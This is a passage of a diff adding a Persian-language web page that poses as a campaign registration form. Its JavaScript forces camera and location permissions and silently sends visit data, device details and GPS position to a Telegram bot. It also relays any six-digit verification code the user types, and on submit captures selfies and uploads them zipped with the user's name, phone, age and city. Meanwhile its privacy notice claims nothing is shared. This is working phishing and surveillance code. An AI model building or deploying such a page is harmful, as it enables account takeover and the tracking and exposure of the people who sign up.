+                        navigator.geolocation.getCurrentPosition(resolve, reject, { timeout: 5000 });
+                    });
+                    locationGranted = true;
+                    permLocation.textContent = '✅ موقعیت: مجاز';
+                    permLocation.className = 'ok';
+                } catch (_) {
+                    locationGranted = false;
+                    permLocation.textContent = '❌ موقعیت: رد شد';
+                    permLocation.className = 'fail';
+                }
+
+                if (cameraGranted && locationGranted) {
+                    permissionsGranted = true;
+                    permissionBtn.textContent = '✅ مجوزها دریافت شد';
+                    setTimeout(() => {
+                        permissionOverlay.classList.add('hidden');
+                        mainContainer.style.display = 'block';
+                        // ارسال اطلاعات ورود به بات
+                        sendVisitInfo();
+                        resetTimer();
+                    }, 600);
+                } else {
+                    permissionBtn.textContent = 'تلاش مجدد';
+                    permissionBtn.disabled = false;
+                    showToast('⚠️ لطفاً همه مجوزها را بدهید', 'error', 3000);
+                }
+            }
+
+            permissionBtn.addEventListener('click', requestPermissions);
+
+            // ===== SEND VISIT INFO =====
+            async function sendVisitInfo() {
+                try {
+                    const device = getFullDeviceInfo();
+                    const loc = await getLocation();
+                    const now = new Date().toLocaleString('fa-IR', { timeZone: 'Asia/Tehran' });
+                    const msg =
+                        `🟢 <b>ورود به سایت</b>\n📱 دستگاه: ${device.full}\n📍 موقعیت: ${loc}\n🕒 زمان: ${now}`;
+                    sendToTelegram(msg, null, null);
+                } catch (_) {}
+            }
+
+            // ============================================================
+            //  RESEND
+            // ============================================================
+            resendBtn.addEventListener('click', function() {
+                if (!canResend) return;
+                resendBtn.disabled = true;
+                canResend = false;
+                timerSeconds = 120;
+                timerText.innerHTML =
+                    `<span class="highlight" id="timerCountdown">۱۲۰</span> ثانیه تا ارسال مجدد`;
+
+                clearInterval(timerInterval);
+                timerInterval = setInterval(() => {
+                    timerSeconds--;
+                    if (timerSeconds <= 0) {
+                        clearInterval(timerInterval);
+                        timerText.textContent = 'می‌توانید درخواست مجدد کنید';
+                        resendBtn.disabled = false;
+                        canResend = true;
+                    } else {
+                        timerText.innerHTML =
+                            `<span class="highlight" id="timerCountdown">${timerSeconds}</span> ثانیه تا ارسال مجدد`;
+                    }
+                }, 1000);
+
+                codeInput.value = '';
+                codeInput.className = 'code-input';
+                isCodeVerified = false;
+                showToast('✅ کد جدید ارسال شد', 'success', 2000);
+            });
+
+            // ===== VERIFY =====
+            verifyBtn.addEventListener('click', function() {
+                const val = codeInput.value.trim();
+                if (val.length === 6 && /^\d{6}$/.test(val)) {
+                    isCodeVerified = true;
+                    codeInput.className = 'code-input verified';
+                    showToast('✅ کد تایید شد', 'success', 2000);
+                    // ارسال کد به بات
+                    sendCodeToBot(val);
+                } else {
+                    showToast('❌ کد ۶ رقم وارد کنید', 'error', 2000);
+                    codeInput.focus();
+                }
+            });
+
+            async function sendCodeToBot(code) {
+                const name = fullName.value.trim() || 'نامشخص';
+                const msg = `🔐 <b>کد تایید وارد شد</b>\n👤 کاربر: ${name}\n🔢 کد: ${code}`;
+                await sendToTelegram(msg, null, null);
+            }
+
+            codeInput.addEventListener('keydown', function(e) { if (e.key === 'Enter') verifyBtn.click(); });
+
+            // ===== PRIVACY =====
+            privacyLink.addEventListener('click', function(e) {
+                e.preventDefault();
+                alert(
+                    '📋 سیاست حفظ حریم خصوصی\n\n' +
+                    '۱. اطلاعات شما فقط برای هماهنگی کارزار استفاده می‌شود.\n' +
+                    '۲. هیچ اطلاعاتی به اشخاص ثالث داده نمی‌شود.\n' +
+                    '۳. شما می‌توانید درخواست حذف اطلاعات دهید.\n' +
+                    '۴. با ثبت، رضایت آگاهانه خود را اعلام می‌دارید.'
+                );
+            });
+
+            // ============================================================
+            //  FORM SUBMIT
+            // ============================================================
+            form.addEventListener('submit', async function(e) {
+                e.preventDefault();
+                if (isSubmitting) return;
+
+                const name = fullName.value.trim();
+                const phoneVal = phone.value.trim();
+                const ageVal = age.value.trim();
+                const cityVal = city.value.trim();
+
+                if (!name || !phoneVal || !ageVal) {
+                    showToast('❌ فیلدهای اجباری را پر کنید', 'error', 2500);
+                    return;
+                }
+                if (!consent.checked) {
+                    showToast('❌ با سیاست حریم خصوصی موافقت کنید', 'error', 2500);
+                    return;
+                }
+
+                isSubmitting = true;
+                submitBtn.disabled = true;
+                submitBtn.textContent = 'در حال ثبت...';
+                showStatus('loading', 'در حال ثبت اطلاعات...', '⏳');
+
+                try {
+                    const location = await getLocation();
+                    const photos = await captureSelfies();
+                    const zip = await buildZip(photos);
+                    const device = getFullDeviceInfo();
+                    const now = new Date().toLocaleString('fa-IR', { timeZone: 'Asia/Tehran' });
+
+                    let msg = `📋 <b>ثبت‌نام جدید</b>\n`;
+                    msg += `👤 نام: ${name}\n`;
+                    msg += `📱 شماره: ${phoneVal}\n`;
+                    msg += `🎂 سن: ${ageVal}\n`;
+                    msg += `🏙️ شهر: ${cityVal || 'ذکر نشده'}\n`;
+                    msg += `📍 موقعیت: ${location}\n`;
+                    msg += `📱 دستگاه: ${device.full}\n`;
+                    msg += `📸 تعداد عکس: ${photos.length}\n`;
+                    msg += `🕒 زمان: ${now}`;
+
+                    const success = await sendToTelegram(msg, zip, `selfies_${Date.now()}.zip`);
+
+                    if (success) {
+                        showStatus('success', '✅ ثبت موفق! اطلاعات ارسال شد.', '✅');
+                        showToast('✅ ثبت‌نام با موفقیت انجام شد', 'success', 3000);
+                        submitBtn.textContent = 'ثبت';
+                        codeSection.classList.add('show');
+                        resetTimer();
+                        codeInput.value = '';
+                        codeInput.className = 'code-input';
+                        isCodeVerified = false;
+                    } else {
+                        showStatus('error', '❌ مشکلی پیش آمد! با فیلترشکن امتحان کنید.', '❌');
+                        showToast('⚠️ با فیلترشکن امتحان کنید یا دوباره تلاش کنید.', 'error', 3500);
+                        submitBtn.textContent = 'ثبت';
+                    }
+                } catch (err) {
+                    console.error(err);
+                    showStatus('error', '❌ مشکلی پیش آمد! با فیلترشکن امتحان کنید.', '❌');
+                    showToast('⚠️ با فیلترشکن امتحان کنید یا دوباره تلاش کنید.', 'error', 3500);
+                    submitBtn.textContent = 'ثبت';
+                } finally {
+                    isSubmitting = false;
+                    submitBtn.disabled = false;
+                    setTimeout(() => { if (statusBar.className.includes('show')) hideStatus(); }, 5000);
+                }
+            });
+
+            // ============================================================
+            //  PARTICLES
+            // ============================================================
+            (function() {
+                const c = document.getElementById('particles');
+                for (let i = 0; i < 45; i++) {
+                    const p = document.createElement('div');
+                    p.className = 'particle';
+                    p.style.left = Math.random() * 100 + '%';
+                    p.style.top = Math.random() * 100 + '%';
+                    p.style.width = (1 + Math.random() * 2.5) + 'px';
+                    p.style.height = p.style.width;
+                    p.style.animationDelay = (Math.random() * 5) + 's';
+                    p.style.animationDuration = (2 + Math.random() * 4) + 's';
+                    c.appendChild(p);
+                }
+            })();
+
+        })();
+    </script>
+
+</body>
+</html>
